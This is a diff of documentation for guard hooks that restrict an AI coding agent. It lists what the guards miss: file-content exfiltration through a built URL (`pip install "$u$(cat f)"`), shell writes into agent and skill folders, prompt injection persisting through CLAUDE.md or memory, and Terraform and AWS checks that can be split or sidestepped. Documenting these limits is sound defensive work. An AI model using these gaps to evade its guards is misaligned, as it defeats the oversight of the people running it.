@@ -527,7 +527,12 @@ when it would be worth lifting.
   repo's `.bashrc` and any `profile.ps1` are guarded wherever they sit, as
   they are often linked to the live one. Run git in a checkout that
   merely contains a guarded file (`git stash`, `git reset --hard`) and the
-  file changes unnamed. A script that writes a guarded file after it starts (`python scripts/configure.py`) is not seen. cmd's
+  file changes unnamed. In another worktree of the repository the live mods sit in, commits, branches and checkouts
+  run; git that changes what worktrees share (`config`, `remote`, `update-ref`, `symbolic-ref`, `replace`,
+  `filter-branch`, `worktree remove`/`move`, `submodule` changes) is denied. An agent, skill or command is written with
+  `Write` or `Edit`, whose content is checked for `bypassPermissions`, `disableAllHooks` and its own `hooks:`; a shell
+  command that writes into `.claude/agents`, `skills` or `commands` is denied, and `allowed-tools` in its front matter
+  is not checked (mods still run on a pre-approved tool). A script that writes a guarded file after it starts (`python scripts/configure.py`) is not seen. cmd's
   `AutoRun` registry key and the Windows user environment set through the registry are not read. For all of these the real control
   is managed settings: `permissions.deny` for `Edit(...)` and
   `allowManagedHooksOnly` (see the baseline above).
@@ -753,7 +758,10 @@ when it would be worth lifting.
     repository, which stay allowed as a route out. A URL kept in a variable
     and filled in later (`u=https://x/; pip install "$u$(cat f)"`), a host
     with no scheme (`docker pull host/$(cat f)`) and a cmd `%var%` are not
-    read as a built URL. Untrusted text that reaches the
+    read as a built URL. Inputs to `gh workflow run` on the session's own
+    repository are allowed like its comments. Text the model writes into
+    `CLAUDE.md` or memory is read clean by every later session, so an
+    injection can carry itself over that way. Untrusted text that reaches the
     session without one of the listed sources is also missed: a file inside
     the project (a cloned repo's README after `git clone` taints, but an
     old checkout does not), a package's install script, and a `cat` of a
@@ -793,14 +801,24 @@ when it would be worth lifting.
   IAM and EC2 denies are; a runbook that only weakens a setting (a public
   access block, versioning) with no Delete, Disable, Remove or like verb in its name
   runs, and so does an `executeScript` step whose names are built at run
-  time. A `cli_pager` set in the AWS config file is not read. On a server
+  time. A `cli_pager` set in the AWS config file is not read, nor is a curl
+  `.curlrc` that adds `--aws-sigv4` (a `-K` file on a call to
+  amazonaws.com is denied). A signed request runs only as a plain GET or
+  HEAD of a read, so a read sent as a POST (a JSON API's `Scan`) is denied
+  too. Turning off
+  deletion protection (`--no-deletion-protection`) runs: the delete it
+  allows is denied. On a server
   that is not AWS's, input nested deeper than 8 levels is not read.
 - **terraform-guard.** `cdktf deploy` without `--auto-approve` runs (it
   asks); `pulumi up --yes` and other IaC tools are not read. `terraform
   refresh`, the same as `apply -refresh-only -auto-approve`, runs: it
   changes only the state to match what exists. `state mv` and `import` run.
   `workspace delete "$WS"` is denied, as the workspace name could be
-  `-force`.
+  `-force`. A plan applied in a later command is not checked for review in
+  between: the guard reads one command at a time. Within one command, a
+  terraform plan (or a `make`, `just` or `task` plan target) before an apply
+  denies it, even a plan of another file (`terraform plan -out=new &&
+  terraform apply reviewed`): run them apart.
   An HCP Terraform server is known by `terraform`, `tfe`, `hcp` or `tofu` in
   its name.
 - **tf-lint.** A world CIDR named in another file (a `locals.tf`, a module's
@@ -809,7 +827,10 @@ when it would be worth lifting.
   (`resource "aws_kms_key" /* x */ "k"`) hides the block from the KMS rule.
   A CIDR built by a function or a non-literal interpolation
   (`format("0.0.0.0/%d", 0)`, `"0.0.0.0/${0}"`) is not read. A Terraform file
-  named by its Windows 8.3 short name (`MAIN~1.TF`) is not read.
+  named by its Windows 8.3 short name (`MAIN~1.TF`) is not read. An ARN built
+  by `format()` or `join()` is not read, nor is a value set in a `.tfvars`
+  file. A turned-off S3 versioning is not a finding (no rule reads
+  versioning).
 
 ### Limits noted in the Dec 11 audit
 
